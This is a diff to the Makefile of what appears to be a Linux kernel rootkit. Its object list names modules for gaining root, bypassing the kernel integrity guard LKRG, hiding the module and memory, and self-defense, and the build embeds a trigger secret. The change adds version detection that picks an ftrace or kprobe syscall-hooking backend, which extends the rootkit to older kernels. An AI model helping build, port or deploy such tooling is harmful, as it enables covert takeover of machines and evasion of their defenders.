@@ -26,6 +26,28 @@ BLOB_KEY_FILE = $(RELEASE_DIR)/.blob_key
 # Kernel module build
 obj-m += $(MODULE_NAME).o
 
+
+
+
+# TARGET_KVER: build for a different kernel version (cross-kernel build)
+# Usage: make release TARGET_KVER=6.8.0-147-generic KDIR=/path/to/headers
+# Or:   make release TARGET_KVER=6.8.0-147-generic (uses /lib/modules/$(TARGET_KVER)/build)
+TARGET_KVER ?= $(shell uname -r)
+KDIR ?= /lib/modules/$(TARGET_KVER)/build
+
+# Hook backend: >=4.17 uses ftrace IPMODIFY; <4.17 (3.10 RHEL7 / 4.4
+# Photon) uses the kprobe backend — no __x64_sys_* wrappers exist there.
+# Parse TARGET_KVER major.minor: if major<4 OR (major==4 AND minor<17)
+# link kprobe_helper.o instead of ftrace_helper.o.
+NCH_KVER_MAJOR := $(word 1,$(subst ., ,$(TARGET_KVER)))
+NCH_KVER_MINOR := $(word 2,$(subst ., ,$(TARGET_KVER)))
+NCH_USE_KPROBE := $(shell [ "$(NCH_KVER_MAJOR)" -lt 4 ] || { [ "$(NCH_KVER_MAJOR)" -eq 4 ] && [ "$(NCH_KVER_MINOR)" -lt 17 ]; } && echo 1)
+ifeq ($(NCH_USE_KPROBE),1)
+NCH_HOOK_OBJ := ftrace/kprobe_helper.o
+else
+NCH_HOOK_OBJ := ftrace/ftrace_helper.o
+endif
+
 $(MODULE_NAME)-objs := main.o \
     modules/reset_tainted.o \
     modules/become_root.o \
@@ -46,17 +68,11 @@ $(MODULE_NAME)-objs := main.o \
     modules/lkrg_bypass.o \
     modules/sysrq_hook.o \
     modules/selfdefense.o \
-    modules/hide_module.o modules/trace.o ftrace/ftrace_helper.o \
+    modules/hide_module.o modules/trace.o $(NCH_HOOK_OBJ) \
     modules/mod_tree_hide.o \
     modules/mem_hide.o \
     modules/hidden_patterns.o \
     modules/hiding_notify.o
-
-# TARGET_KVER: build for a different kernel version (cross-kernel build)
-# Usage: make release TARGET_KVER=6.8.0-147-generic KDIR=/path/to/headers
-# Or:   make release TARGET_KVER=6.8.0-147-generic (uses /lib/modules/$(TARGET_KVER)/build)
-TARGET_KVER ?= $(shell uname -r)
-KDIR ?= /lib/modules/$(TARGET_KVER)/build
 
 # Bake trigger secret into the module via generated header (robust against
 # make/gcc quote-stripping through the kernel sub-make).
